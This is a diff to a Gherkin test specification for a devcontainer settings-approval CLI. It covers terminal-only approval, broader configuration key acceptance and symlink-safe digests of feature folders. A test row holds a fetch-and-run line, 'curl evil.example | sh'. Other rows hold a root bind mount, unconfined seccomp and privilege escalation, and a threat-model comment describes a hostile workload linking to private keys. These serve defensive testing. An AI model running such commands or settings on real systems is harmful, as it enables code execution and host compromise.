@@ -251,10 +251,7 @@ Feature: Review and record approval of exact settings
     Examples:
       | edit                                                        |
       | reorder YAML and JSON keys and add comments and whitespace   |
-      | spell default workspace and empty environment explicitly    |
-      | omit both manifest users that equal the effective host UID  |
       | change JSON string escaping without changing decoded values |
-      | change unused editor and accepted image-label display data  |
       | change Git HEAD, origin and an ordinary source file         |
       | negotiate another supported Engine API version              |
 
@@ -296,22 +293,6 @@ Feature: Review and record approval of exact settings
       | 0:0       |
       | 2000:3000 |
       | worker    |
-
-  @slice-4 @ID-APPROVAL-05 @local-engine-fixture
-  Scenario Outline: Refuse a manifest identity different from the effective host UID
-    Given an approval checkout and isolated host state
-    And "<field>" requests a positive UID different from the process effective UID
-    When itos-container runs with "<command> --json"
-    Then it reports approval problem "approval.identity.mismatch" with exit 1 and field "<field>"
-    And no approval record or frozen input is produced
-    And no engine mutation or image acquisition was attempted
-
-    Examples:
-      | command | field         |
-      | doctor  | containerUser |
-      | doctor  | remoteUser    |
-      | approve | containerUser |
-      | approve | remoteUser    |
 
   @slice-4 @ID-APPROVAL-06
   Scenario Outline: Root and unavailable host identities cannot yield an approval candidate
@@ -453,7 +434,7 @@ Feature: Review and record approval of exact settings
   # Bare approve's review of an allowlist-v1 candidate prints these lines in this order, then the
   # unused fields, the differences and the y/N prompt as it does today:
   #   Effective settings: <canonical settings, escaped as today>
-  #   allowlist-v1: checkout-only host mount at /workspace; UID:GID override; no supplementary groups; read-only root; dropped capabilities; no-new-privileges; internal network with no route out; no ports, grants or hooks; ephemeral tmpfs; pids limit 4096
+  #   allowlist-v1: checkout mounted at /workspace; UID:GID override; no supplementary groups; read-only root; dropped capabilities; no-new-privileges; internal network with no route out; no credential grants; ephemeral tmpfs; pids limit 4096
   #   This profile grants network. The worker can reach only these host names, through an owned proxy, by CONNECT on port 443:
   #   network.allow: <name>, one line per name in list order
   #   No TLS interception: the proxy verifies the CONNECT name and the first ClientHello's SNI.
@@ -724,12 +705,13 @@ Feature: Review and record approval of exact settings
   # Local feature folder digest (G4), per file-path entry: R is resolvedFilePath with symbolic
   # links resolved (filepath.EvalSymlinks); R must be a directory. The folder may lie anywhere: the
   # review shows the path as the CLI gave it and R, so a folder outside the checkout is visible. The
-  # walk visits every entry below R, names sorted by bytes, following every symbolic link as a copy
-  # would, so a link inside the folder to a checkout file the workload can edit is covered by that
-  # file's content. A directory whose device and inode are already on the current path is a loop.
-  # Each entry is {path, type, mode, sha256}: path relative to R with "/" separators (link names,
-  # not targets), type "dir" or "file", mode the followed target's permission bits & 07777 as four
-  # octal digits, sha256 the lowercase hex SHA-256 of a file's bytes and null for a directory. A
+  # walk visits every entry below R, names sorted by bytes, and follows no symbolic link below R
+  # (the owner approved this, 2026-12-09, with the threat model at ID-APPROVAL-102): a link is an
+  # entry of its own and what it points to is never read. Each entry is {path, type, mode, sha256}
+  # and, for a link only, target: path relative to R with "/" separators, type "dir", "file" or
+  # "link", mode the permission bits & 07777 as four octal digits ("0777" for a link), sha256 the
+  # lowercase hex SHA-256 of a file's bytes and null for a directory or a link, target a link's
+  # text as it reads. A
   # file is checked by stat, opened non-blocking and checked again by fstat (same device, inode and
   # type). The digest is "sha256:" and the hex SHA-256 of the canonical JSON array of these
   # entries in path byte order, the root itself excluded. Bounds per folder: 10000 entries, depth
@@ -953,7 +935,7 @@ Feature: Review and record approval of exact settings
     Then doctor reports the independently calculated fingerprint and complete effective settings
     And doctor reports devcontainer member "/devcontainer/configuration/privileged" as true
     And the devcontainer CLI was called once with the read-configuration arguments for the checkout
-    And the devcontainer CLI saw exactly the environment names "DOCKER_HOST HOME PATH"
+    And the devcontainer CLI saw exactly the environment names "BUILDX_NO_DEFAULT_ATTESTATIONS DOCKER_HOST HOME PATH"
     And its standard output does not say "itos-marker-97"
     And it exits with code 0
     And the approval checkout and host state are unchanged
@@ -1022,7 +1004,7 @@ Feature: Review and record approval of exact settings
     Examples:
       | change                                                | pointer                |
       | resolve the OCI feature to another manifest digest    | /devcontainer/features |
-      | change the OCI feature reference to node:2            | /devcontainer/features |
+      | change the OCI feature reference to node:2            | /devcontainer/features /manifest/configuration/features/ghcr.io~1devcontainers~1features~1node:2 |
       | change one byte of the lock file                      | /devcontainer/lock     |
       | remove the lock file                                  | /devcontainer/lock     |
 
@@ -1076,7 +1058,6 @@ Feature: Review and record approval of exact settings
       | add an empty file beside install.sh                                     |
       | remove execute permission from install.sh                               |
       | rename install.sh to setup.sh                                           |
-      | rewrite the bytes of the checkout file the folder's link points to      |
       | replace the folder with a link to a copy holding an edited install.sh   |
 
   @slice-97 @ID-APPROVAL-82 @local-engine-fixture
@@ -1093,8 +1074,6 @@ Feature: Review and record approval of exact settings
       | defect                                                                             | command |
       | holds a named pipe                                                                 | doctor  |
       | is a link to a copy outside the checkout holding a directory its owner cannot read | doctor  |
-      | holds a dangling link                                                              | doctor  |
-      | holds a link to its own parent directory                                           | doctor  |
       | is replaced by a regular file                                                      | doctor  |
       | holds 10001 entries                                                                | doctor  |
       | holds a named pipe                                                                 | approve |
@@ -1263,12 +1242,12 @@ Feature: Review and record approval of exact settings
     And it exits with code 0
 
   @slice-4 @ID-APPROVAL-11 @local-engine-fixture
-  Scenario Outline: Bare approve without a review terminal refuses and names the optional route
+  Scenario Outline: Bare approve without a review terminal refuses and names the terminal
     Given an approval checkout and isolated host state
     And approval state is "<state>"
     When bare approve runs with "<streams>" and input "y"
     Then it reports approval problem "approve.confirmation-required" with exit 1
-    And its guidance names "--fingerprint <value>" and "itos container doctor"
+    And its guidance names "itos container approve" and "terminal"
     And it never prompts or records approval
     And the approval checkout and host state are unchanged
 
@@ -1279,31 +1258,22 @@ Feature: Review and record approval of exact settings
       | missing  | terminal stdin, redirected stdout|
       | missing  | redirected stdin, terminal stdout|
 
-  @slice-4 @ID-APPROVAL-12 @local-engine-fixture
-  Scenario Outline: The optional exact fingerprint approves only the inspected candidate
-    Given an approval checkout and isolated host state
-    When approve runs without a terminal with the independently calculated exact fingerprint and "<mode>"
-    Then it reports matching approval for that fingerprint without a prompt and exits with code 0
-    And the sole active approval is the exact candidate at generation "1" in protected host state
-    And its approval output follows the requested plain or JSON mode
-    And no engine mutation or image acquisition was attempted
+  # ID-APPROVAL-12 (the exact fingerprint approves the inspected candidate in plain and JSON
+  # modes) is retired: every approval holds a devcontainer configuration, so no fingerprint approves
+  # one without a terminal (the person, 2026-12-09). ID-APPROVAL-104 expects the same four modes to
+  # refuse with approve.terminal-required, and ID-APPROVAL-07 covers a terminal yes storing exactly
+  # the inspected candidate.
 
-    Examples:
-      | mode                       |
-      | plain                      |
-      | --json                     |
-      | inherited ITOS_JSON=1      |
-      | ITOS_JSON=1 with --no-json  |
-
-  # Slice-80: the exact fingerprint of a Linux arm64 candidate approves it, and the
-  # record stored is the oracle's arm64 settings. The Given is ID-APPROVAL-71's.
+  # Slice-80: a terminal yes approves a Linux arm64 candidate, and the record stored is the oracle's
+  # arm64 settings. The Given is ID-APPROVAL-71's. It was approved by the exact fingerprint until
+  # 2026-12-09, when every approval began to need a terminal.
   # Today this fails at the first Then: approve reports doctor.engine.platform.
   @slice-80 @ID-APPROVAL-72 @local-engine-fixture
-  Scenario: The exact fingerprint approves a Linux arm64 candidate
+  Scenario: A terminal yes approves a Linux arm64 candidate
     Given an approval checkout and isolated host state
     And the selected Engine API fixture reports Linux arm64 for the engine and every cached image
-    When approve runs without a terminal with the independently calculated exact fingerprint and "--json"
-    Then it reports matching approval for that fingerprint without a prompt and exits with code 0
+    When bare approve runs at a terminal and receives "y" after the review
+    Then it exits with code 0
     And the sole active approval is the exact candidate at generation "1" in protected host state
     And no engine mutation or image acquisition was attempted
 
@@ -1316,12 +1286,12 @@ Feature: Review and record approval of exact settings
 
     Examples:
       | value                                      | rule                       | exit |
-      | a valid SHA-256 fingerprint for old settings | approve.fingerprint        | 1    |
-      | a SHA-256 fingerprint for another checkout   | approve.fingerprint        | 1    |
-      | uppercase hexadecimal                       | approve.fingerprint-format | 2    |
-      | a bare hexadecimal digest without sha256:   | approve.fingerprint-format | 2    |
-      | an empty flag value                         | approve.fingerprint-format | 2    |
-      | a short digest                              | approve.fingerprint-format | 2    |
+      | a valid SHA-256 fingerprint for old settings | approve.terminal-required | 1    |
+      | a SHA-256 fingerprint for another checkout   | approve.terminal-required | 1    |
+      | uppercase hexadecimal                       | approve.terminal-required | 1    |
+      | a bare hexadecimal digest without sha256:   | approve.terminal-required | 1    |
+      | an empty flag value                         | approve.terminal-required | 1    |
+      | a short digest                              | approve.terminal-required | 1    |
 
   @slice-4 @ID-APPROVAL-14 @local-engine-fixture
   Scenario Outline: Consent cannot approve settings changed while the review was visible
@@ -1365,7 +1335,7 @@ Feature: Review and record approval of exact settings
     And the review before its prompt says, in this order:
       | text |
       | Effective settings: |
-      | allowlist-v1: checkout-only host mount at /workspace; UID:GID override; no supplementary groups; read-only root; dropped capabilities; no-new-privileges; internal network with no route out; no ports, grants or hooks; ephemeral tmpfs; pids limit 4096 |
+      | allowlist-v1: checkout mounted at /workspace; UID:GID override; no supplementary groups; read-only root; dropped capabilities; no-new-privileges; internal network with no route out; no credential grants; ephemeral tmpfs; pids limit 4096 |
       | This profile grants network. The worker can reach only these host names, through an owned proxy, by CONNECT on port 443: |
       | network.allow: api.example.com |
       | network.allow: registry.example.org |
@@ -1492,7 +1462,7 @@ Feature: Review and record approval of exact settings
     And its standard output says, in this order:
       | text |
       | "profile":"allowlist-v1" |
-      | allowlist-v1: checkout-only host mount at /workspace; UID:GID override; no supplementary groups; read-only root; dropped capabilities; no-new-privileges; internal network with no route out; no ports, grants or hooks; ephemeral tmpfs; pids limit 4096 |
+      | allowlist-v1: checkout mounted at /workspace; UID:GID override; no supplementary groups; read-only root; dropped capabilities; no-new-privileges; internal network with no route out; no credential grants; ephemeral tmpfs; pids limit 4096 |
       | This profile grants network. The worker can reach only these host names, through an owned proxy, by CONNECT on port 443: |
       | network.allow: api.example.com |
       | network.allow: registry.example.org |
@@ -1676,7 +1646,7 @@ Feature: Review and record approval of exact settings
   Scenario Outline: Store approval under the selected host state root with private permissions
     Given an approval checkout and isolated host state
     And the child state location is "<location>" with umask "0000"
-    When approve runs without a terminal with the independently calculated exact fingerprint and "--json"
+    When bare approve runs at a terminal and receives "y" after the review
     Then approval storage outcome is "<outcome>" at "<path>" with exit <exit>
     And all created managed directories are owned by the effective UID with mode 0700
     And all created records and locks are owned by the effective UID with mode 0600
@@ -1696,8 +1666,8 @@ Feature: Review and record approval of exact settings
   @slice-4 @ID-APPROVAL-32 @local-engine-fixture
   Scenario Outline: First approval works without fchmodat2 regardless of umask
     Given an approval checkout and isolated host state
-    When approve runs with the exact fingerprint without fchmodat2 and with umask "<umask>"
-    Then it reports matching approval for that fingerprint without a prompt and exits with code 0
+    When approve runs at a terminal and receives "y" without fchmodat2 and with umask "<umask>"
+    Then it exits with code 0
     And the sole active approval is the exact candidate at generation "1" in protected host state
     And all created managed directories are owned by the effective UID with mode 0700
     And all created records and locks are owned by the effective UID with mode 0600
@@ -1966,8 +1936,6 @@ Feature: Review and record approval of exact settings
 
     Examples:
       | defect                                    | rule                       | exit |
-      | unsupported manifest initializeCommand    | manifest.unsupported       | 2    |
-      | hidden image label requests a user         | manifest.metadata          | 2    |
       | cached image is absent                    | doctor.image.missing       | 3    |
       | daemon identity changes during inspection | doctor.engine.changed      | 1    |
       | checkout root changes during inspection   | doctor.checkout.changed    | 1    |
@@ -1988,8 +1956,6 @@ Feature: Review and record approval of exact settings
 
     Examples:
       | defect                                 | rule                 | exit |
-      | unsupported manifest initializeCommand | manifest.unsupported | 2    |
-      | hidden image label requests a user     | manifest.metadata    | 2    |
       | cached image is absent                 | doctor.image.missing | 3    |
       | the selected manifest is absent        | manifest.missing     | 2    |
 
@@ -1997,7 +1963,7 @@ Feature: Review and record approval of exact settings
   Scenario: Successful approval executes no checkout helpers and exposes no host control mount
     Given an approval checkout and isolated host state
     And executable marker fixtures for Git hooks, fsmonitor, credential helpers, builds and PATH tools
-    When approve runs without a terminal with the independently calculated exact fingerprint and "--json"
+    When bare approve runs at a terminal and receives "y" after the review
     Then the sole active approval is the exact candidate at generation "1" in protected host state
     And no executable marker was created
     And the checkout is unchanged and only approval state was written
@@ -2050,7 +2016,7 @@ Feature: Review and record approval of exact settings
       | plain                   | y after review      | escaped review before consent          | 0    |
       | --json                  | no fingerprint      | confirmation-required JSON, no prompt   | 1    |
       | inherited ITOS_JSON=1    | no fingerprint      | confirmation-required JSON, no prompt   | 1    |
-      | --json                  | exact fingerprint   | one matching JSON object, no prompt     | 0    |
+      | --json                  | exact fingerprint   | terminal-required JSON, no prompt       | 1    |
 
   @slice-4 @ID-APPROVAL-33 @local-engine-fixture
   Scenario Outline: Terminal approval escapes Unicode controls in current settings and prior differences
@@ -2095,7 +2061,8 @@ Feature: Review and record approval of exact settings
   Scenario Outline: Plain approval status escapes Unicode controls without changing approved settings
     Given an approval checkout and isolated host state
     And approval review contains "<controls>" controls in the "current" environment
-    When approve runs without a terminal with the independently calculated exact fingerprint and ""
+    And a seeded matching approval at generation "1"
+    When bare approve runs at a terminal with no answer available
     Then the plain approval status escapes "<controls>" controls and preserves the effective settings
     And it exits with code 0
     And the sole active approval is the exact candidate at generation "1" in protected host state
@@ -2144,3 +2111,379 @@ Feature: Review and record approval of exact settings
       | plain                 | redirected stdin, terminal stdout |
       | --json                | terminal stdin and stdout         |
       | inherited ITOS_JSON=1 | terminal stdin and stdout         |
+
+  # Slice-111: the approval accepts every devcontainer.json key and feature. The person's call
+  # (decisions.md:436, 2026-12-04): every devcontainer feature is supported, the one guard is the
+  # approval of the merged configuration's fingerprint, and what the person approved at a terminal
+  # is accepted, privileged included. No guard is added, so no threat model: this removes the
+  # manifest check's key allowlist and keeps the approval.
+  #
+  # What changes in the manifest check (doctor, approve and run share it). Every key of the file is
+  # accepted, whatever its value, and so is a features object of any options (run too: slice-98's
+  # `Features: command == doctor || approve` goes). Named containerUser and remoteUser are accepted
+  # (manifest.identity and approval.identity.mismatch go): the run already runs as the approved
+  # uid:gid whatever the file names. What stays is the check of the keys the product itself reads:
+  # a readable, parseable, duplicate-free file; an `image` that is a pinned reference (the approval
+  # binds that image's ID, looked up before the CLI builds anything); `name` a string; the
+  # `workspaceFolder` rule (/workspace or an existing real subdirectory); the `containerEnv` rules
+  # (strings, reserved names, no `${`); and no `${` in name, image or workspaceFolder. Other keys may
+  # hold `${localEnv:NAME}` and the like: the CLI resolves them at the run with the environment the
+  # run gives it, DOCKER_HOST, HOME and PATH alone, and the approval shows them unresolved.
+  # Nothing about the image's own devcontainer.metadata label changes (manifest.metadata stays);
+  # that check is a separate list, left for the manager to rule on.
+  #
+  # Three keys stay refused, as manifest.unsupported at the key: build, dockerFile and
+  # dockerComposeFile. Measured with the CLI 0.86.0 (`devcontainer up` with "image" and a "build"
+  # object): the CLI builds from the Dockerfile and ignores the image, so what runs is an image the
+  # approval never looked up, built from files it does not fingerprint. Accepting them needs an
+  # approval that binds a build, which is its own item. This is the one contradiction of "every key"
+  # and it names a measured fact, not an attacker.
+  #
+  # How the snapshot holds the whole configuration. The record's manifest member gains
+  # `configuration`: the file's whole content, comments and trailing commas removed, as canonical
+  # JSON with every number kept as its literal text (the same rule as devcontainer.configuration).
+  # It is bound by the fingerprint, shown in the review's effective settings, and a change to any
+  # key of it is a difference at /manifest/configuration/<key>. The merged configuration cannot
+  # stand in for it: the CLI re-merges what features and image metadata contribute at every up, so a
+  # generated file built from the merged one would double every mount and securityOpt. A record
+  # written before this member has none and compares as changed at /manifest/configuration, as
+  # slice-97's records did at /devcontainer.
+  #
+  # Files the configuration names by path. Measured with the CLI 0.86.0: with --config pointing
+  # outside the checkout's .devcontainer folder it refuses a local feature ("Resolved path must be a
+  # child of the .devcontainer/ folder"), and with --config in the checkout it reads the local
+  # feature from the checkout at up whatever the override says. So a local feature cannot be copied
+  # out of the checkout and is read from it at up. The approval already fingerprints each local
+  # feature folder (slice-97, devcontainer.features), and run's own readiness reads the CLI and
+  # compares that fingerprint immediately before the generated file is built, so a changed folder is
+  # approval "changed" before up. The window between that comparison and the CLI's read stays open,
+  # as it does for the project's file today before slice-98; it is accepted for now.
+
+  @slice-111 @ID-APPROVAL-89 @local-engine-fixture
+  Scenario Outline: Approve accepts a configuration with keys the restricted profile refused and shows them in the review
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<keys>"
+    When bare approve runs at a terminal and receives "y" after the review
+    Then the terminal review's effective settings hold "<shown>" under "manifest" and "configuration"
+    And it exits with code 0
+    And the sole active approval is the exact candidate at generation "1" in protected host state
+    And the approved record's manifest configuration holds every key the file holds
+
+    Examples:
+      | keys                                                                      | shown                                      |
+      | "privileged": true                                                        | "privileged":true                          |
+      | "runArgs": ["--cap-add=NET_ADMIN"]                                        | "runArgs":["--cap-add=NET_ADMIN"]          |
+      | "mounts": ["type=bind,source=/srv/data,target=/data"]                      | "mounts":["type=bind,source=/srv/data,target=/data"] |
+      | "capAdd": ["SYS_PTRACE"], "securityOpt": ["seccomp=unconfined"]            | "capAdd":["SYS_PTRACE"]                    |
+      | "postCreateCommand": "npm ci", "initializeCommand": "echo host"            | "initializeCommand":"echo host"            |
+      | "features": {"./local-tool": {"flag": true}}                              | "features":{"./local-tool":{"flag":true}}  |
+      | "remoteUser": "vscode", "containerUser": "node"                            | "remoteUser":"vscode"                      |
+      | "forwardPorts": [3000], "hostRequirements": {"cpus": 2}, "init": true      | "forwardPorts":[3000]                      |
+      | "customizations": {"anyEditor": {"settings": {"a": 1}}}                   | "customizations":{"anyEditor"              |
+      | "x-worker": {}, "$schema": "https://example.invalid/schema.json"           | "x-worker":{}                              |
+
+  # Doctor and run take the same check, so a file approve accepts is not refused by either.
+  @slice-111 @ID-APPROVAL-90 @local-engine-fixture
+  Scenario Outline: Doctor and run accept the same keys approve does
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<keys>"
+    When itos-container runs with "<command>"
+    Then its JSON output does not report "manifest.unsupported" or "manifest.identity"
+
+    Examples:
+      | keys                                                  | command                          |
+      | "privileged": true, "runArgs": ["--init"]              | doctor --manifest-only --json    |
+      | "features": {}, "postCreateCommand": "true"            | doctor --json                    |
+      | "remoteUser": "vscode", "mounts": ["type=volume,target=/v"] | run --json -- true          |
+
+  # build, dockerFile and dockerComposeFile stay refused as manifest.unsupported at the key. The
+  # existing refusal scenarios of manifest.feature (ID-MANIFEST-07's build, dockerFile and
+  # dockerComposeFile rows, and ID-MANIFEST-17's neighbours) stay live and are the cover; the fix
+  # removes only the other rows.
+
+  # Any change of any key of the file, one the merged configuration may not show (runArgs is not in
+  # an image's metadata), is a difference the run stops for. The unchanged-from-record case stays
+  # matching.
+  @slice-111 @ID-APPROVAL-92 @local-engine-fixture
+  Scenario Outline: A changed key of the file needs a new approval at that key
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<before>"
+    And a seeded matching approval at generation "1"
+    When the checkout's devcontainer.json is changed to also set "<after>"
+    And itos-container runs with "run -- true"
+    Then run refuses approval "changed" with exit 77 and names "itos container approve"
+    And its error output says "run approval changed at <path>;"
+    And the devcontainer CLI was never called as "up" or "exec"
+
+    Examples:
+      | before                                 | after                                              | path                               |
+      | "runArgs": ["--init"]                  | "runArgs": ["--init", "--privileged"]               | /manifest/configuration/runArgs    |
+      | "postCreateCommand": "true"            | "postCreateCommand": "curl evil.example \| sh"      | /manifest/configuration/postCreateCommand |
+      | "remoteUser": "vscode"                 | "remoteUser": "root"                               | /manifest/configuration/remoteUser |
+      | "mounts": []                           | "mounts": ["type=bind,source=/,target=/host"]       | /manifest/configuration/mounts     |
+
+  # The identity guard is gone: a named user is not a mismatch with the effective UID, because the
+  # run's user is the approved uid:gid, recorded in the manifest member as before.
+  @slice-111 @ID-APPROVAL-93 @local-engine-fixture
+  Scenario Outline: A named user in the configuration is not a mismatch with the effective UID
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<keys>"
+    When bare approve runs at a terminal and receives "y" after the review
+    Then the sole active approval is the exact candidate at generation "1" in protected host state
+    And the approved record's manifest containerUser and remoteUser are the effective UID
+    And it exits with code 0
+
+    Examples:
+      | keys                                              |
+      | "remoteUser": "vscode"                            |
+      | "containerUser": "node"                           |
+      | "remoteUser": "0", "containerUser": "root"         |
+      | "remoteUser": "../../etc", "containerUser": "a,b" |
+
+  # Old scenarios this item supersedes (the fix commit removes or rewrites each and names, in its
+  # body, the new scenario that covers the behaviour; the fix finds any other by running the
+  # features that call the manifest check):
+  #   manifest.feature: ID-MANIFEST-07 (refuse unsupported execution and permission fields) keeps
+  #     only its build, dockerFile and dockerComposeFile rows, the live refusal scenarios stay as their cover; the other
+  #     rows are accepted keys, covered by ID-APPROVAL-89, ID-APPROVAL-90 and ID-RUN-36. ID-MANIFEST-17
+  #     (every lifecycle hook) and the manifest.unsupported rows at lines 637 and 777, ID-MANIFEST-22's
+  #     privileged and remoteUser rows, ID-MANIFEST-25's customizations rows and ID-MANIFEST-23's
+  #     initializeCommand row go the same way; the remaining checks of those scenarios (value,
+  #     reserved, duplicate, syntax) keep their rows.
+  #   approval.feature: ID-APPROVAL-27 and ID-APPROVAL-55 swap their initializeCommand defect for a
+  #     build defect (same rule, manifest.unsupported); the identity-mismatch scenario at line 301
+  #     is covered by ID-APPROVAL-93 and goes.
+  #   doctor.feature: ID-DOCTOR rows at lines 776, 780 and 781 (approval.identity.mismatch) go with
+  #     it, covered by ID-APPROVAL-93.
+  #   run.feature: the initializeCommand row becomes a build row; the two identity.mismatch rows go,
+  #     covered by ID-APPROVAL-93.
+  # The device-and-inode and image-label rules (manifest.metadata) are not touched.
+
+  # Slice-111, after review.
+  #
+  # Local features are used from a private copy. Measured with the CLI 0.86.0: it accepts a local
+  # feature only when its folder is a child of <--workspace-folder>/.devcontainer, whatever --config
+  # says, and it reads the folder from there at up. So a run whose approval holds a local feature
+  # (a devcontainer.features entry of type file-path) copies each approved feature folder into the
+  # run's private directory under a folder named .devcontainer, at the path the approval gives
+  # relative to the configuration's folder, keeping links as links as the approval's digest does. The run
+  # checks that each copy's digest equals the approved one before it calls the CLI; a copy that
+  # differs, because the folder changed after the readiness compare, is approval "changed" at
+  # /devcontainer/features with exit 77 and no CLI call after the read. It then gives the CLI
+  # --workspace-folder <run directory>, --config <run directory>/.devcontainer/devcontainer.json
+  # (the approved configuration, written there) and --override-config as before. The checkout still
+  # reaches the container, bound at /workspace by the generated workspaceMount, so what the CLI's
+  # workspace folder is does not change where the command works. The one visible difference is
+  # ${localWorkspaceFolder} and ${localWorkspaceFolderBasename}: with the run directory as the
+  # workspace folder the CLI would resolve them to it, so the run replaces both, in the generated
+  # configuration only, with the approved checkout's root and base name. A run whose approval holds
+  # no local feature is unchanged: --workspace-folder and --config are the checkout's, as in slice-98.
+  # The window the first spec accepted is closed: a feature swapped after the compare cannot add a
+  # mount, capAdd or privileged through its devcontainer-feature.json, because the copy was
+  # digested after the swap or the swap came after the copy was made.
+  #
+  # The image's devcontainer.metadata label. Its check was part of the same key allowlist and goes
+  # the same way: the merged configuration the approval fingerprints already includes the label's
+  # entries, so a named user, a hook, a mount or any key in it is accepted and is shown by the
+  # review as part of devcontainer.configuration. What stays is that the label is read at all: text
+  # over 64 KiB, not strict JSON, or not an array of objects is still manifest.metadata, since the
+  # CLI could not read it either.
+  #
+  # The review shows a host command. initializeCommand runs on the host at up, through the CLI with
+  # its fixed environment, so the review prints it on a line of its own before the question,
+  # "runs on the host before the container starts: initializeCommand <text>", with the exact text of
+  # each command (a string, or each word of an array or object form). It reads the merged
+  # configuration, so one that an image label or a feature contributes is shown too.
+
+  @slice-111 @ID-APPROVAL-94 @local-engine-fixture
+  Scenario Outline: An image label's hooks, named user and mounts are accepted and shown at approval
+    Given an approval checkout and isolated host state
+    And the cached image's devcontainer.metadata label is <label>
+    When bare approve runs at a terminal and receives "y" after the review
+    Then the terminal review's effective settings hold "<shown>" under "devcontainer" and "configuration"
+    And it exits with code 0
+    And the sole active approval is the exact candidate at generation "1" in protected host state
+
+    Examples:
+      | label                                                                                      | shown                          |
+      | [{"remoteUser":"vscode"}]                                                                  | "remoteUser":"vscode"          |
+      | [{"postCreateCommand":"npm ci","mounts":["type=volume,target=/cache"]}]                    | "postCreateCommand":"npm ci"   |
+      | [{"privileged":true,"capAdd":["SYS_PTRACE"],"customizations":{"anyEditor":{}}}]            | "capAdd":["SYS_PTRACE"]        |
+
+  @slice-111 @ID-APPROVAL-96 @local-engine-fixture
+  Scenario Outline: The review shows a host command's exact text before the question
+    Given an approval checkout and isolated host state
+    And the <source> sets "initializeCommand" to <command>
+    When bare approve runs at a terminal and receives "y" after the review
+    Then the review printed the whole line "runs on the host before the container starts: initializeCommand <text>" before "Approve these settings? y/N: "
+    And it exits with code 0
+
+    Examples:
+      | source                    | command                         | text                    |
+      | checkout's devcontainer.json | "touch /tmp/host-marker"     | touch /tmp/host-marker  |
+      | checkout's devcontainer.json | ["echo", "two words"]         | echo two words          |
+      | cached image's label      | "make host-setup"               | make host-setup         |
+
+  # The restriction line states only what the product's layer holds whatever the file says: the
+  # checkout at /workspace, the approved user and group, read-only root, dropped capabilities,
+  # no-new-privileges, network none, tmpfs and the pids limit. It makes no claim of a
+  # checkout-only host mount, of no ports or of no hooks, which an accepted file can contradict;
+  # the configuration shown above it carries the specifics.
+  @slice-111 @ID-APPROVAL-97 @local-engine-fixture
+  Scenario Outline: The review's restriction line claims only what the product's layer holds
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<keys>"
+    When bare approve runs at a terminal and receives "y" after the review
+    Then the review printed the whole line "offline-v1: checkout mounted at /workspace; UID:GID override; no supplementary groups; read-only root; dropped capabilities; no-new-privileges; network none; no credential grants; ephemeral tmpfs; pids limit 4096" before "Approve these settings? y/N: "
+    And the review before its question does not say "checkout-only", "no ports" or "hooks"
+    And it exits with code 0
+
+    Examples:
+      | keys                                              |
+      | "postCreateCommand": "npm ci"                     |
+      | "mounts": ["type=bind,source=/etc,target=/host"]  |
+      | "appPort": [3000], "forwardPorts": [3000]         |
+
+  # Measured on a real host (privileged, capAdd and runArgs --cap-add and --privileged each run
+  # with Privileged or CapAdd set in the container's HostConfig beside CapDrop ALL, and privileged
+  # also with label=disable). "dropped capabilities" is claimed only when the approved
+  # configuration adds none: no privileged true, no capAdd entry, no --privileged or --cap-add in
+  # runArgs. Otherwise the line says what the file adds, and the configuration above carries the
+  # specifics. No refusal and no change to what runs.
+  @slice-111 @ID-APPROVAL-98 @local-engine-fixture
+  Scenario Outline: The restriction line does not claim dropped capabilities the file adds back
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<keys>"
+    When bare approve runs at a terminal and receives "y" after the review
+    Then the review printed the whole line "offline-v1: checkout mounted at /workspace; UID:GID override; no supplementary groups; read-only root; capabilities added by the file (<adds>); no-new-privileges; network none; no credential grants; ephemeral tmpfs; pids limit 4096" before "Approve these settings? y/N: "
+    And the review before its question does not say "dropped capabilities"
+    And it exits with code 0
+
+    Examples:
+      | keys                                         | adds       |
+      | "privileged": true                           | privileged |
+      | "capAdd": ["SYS_ADMIN"]                      | capAdd     |
+      | "runArgs": ["--privileged"]                  | runArgs    |
+      | "runArgs": ["--cap-add=ALL"]                 | runArgs    |
+      | "privileged": true, "capAdd": ["NET_ADMIN"]  | privileged, capAdd |
+
+  # Review finding: what an image label or a feature adds reaches the approval only through the
+  # merged configuration. The line reads those settings as well as the file's own.
+  @slice-111 @ID-APPROVAL-100 @local-engine-fixture
+  Scenario Outline: The restriction line does not claim dropped capabilities that the merged configuration adds back
+    Given an approval checkout and isolated host state
+    And the devcontainer CLI merges "<member>" as <value>
+    When bare approve runs at a terminal and receives "y" after the review
+    Then the review printed the whole line "offline-v1: checkout mounted at /workspace; UID:GID override; no supplementary groups; read-only root; capabilities added by the file (<adds>); no-new-privileges; network none; no credential grants; ephemeral tmpfs; pids limit 4096" before "Approve these settings? y/N: "
+    And the review before its question does not say "dropped capabilities"
+    And it exits with code 0
+
+    Examples:
+      | member     | value                 | adds       |
+      | privileged | true                  | privileged |
+      | capAdd     | ["NET_ADMIN"]         | capAdd     |
+      | runArgs    | ["--cap-add=ALL"]     | runArgs    |
+
+  # The owner approved (2026-12-09): a link in a local feature folder is kept as a link and never
+  # followed, in the approval's folder digest and in the run's copy. Threat model: the attacker is a
+  # hostile workload that controls the checkout between runs. It puts a link in the feature folder
+  # to a host file the person can read, such as a private key, and the digest or the copy would
+  # read that file and carry its bytes into the image. The guard stops that read-through, and a
+  # feature that links to a file inside its own folder keeps working. Accepted: the digest records
+  # a link's target text and no more, so a link to a checkout file is not covered by that file's
+  # bytes. The folder itself, as the CLI names it, is still resolved.
+  # Slice-111 after review: the digest of a folder whose link is kept as a link is the canonical entry
+  # {path, type "link", mode "0777", sha256 null, target the link's text}, sorted among the others.
+  @slice-111 @ID-APPROVAL-102 @local-engine-fixture
+  Scenario Outline: A link in a local feature folder is digested as a link and what it points to is never read
+    Given an approval checkout and isolated host state
+    And the checkout holds the local feature folder ".devcontainer/local-tool"
+    And the local feature folder <defect>
+    When itos-container runs with "doctor --json"
+    Then it exits with code 0
+    And doctor reports one file-path feature "./local-tool" whose digest keeps each link as a link
+
+    Examples:
+      | defect                                                                       |
+      | holds a link to a file outside the checkout that its owner cannot read       |
+      | holds a dangling link                                                        |
+      | holds a link to its own parent directory                                     |
+
+  @slice-111 @ID-APPROVAL-103 @local-engine-fixture
+  Scenario: A change to the bytes a local feature's link points to is not a change to the feature
+    Given an approval checkout and isolated host state
+    And the checkout holds the local feature folder ".devcontainer/local-tool"
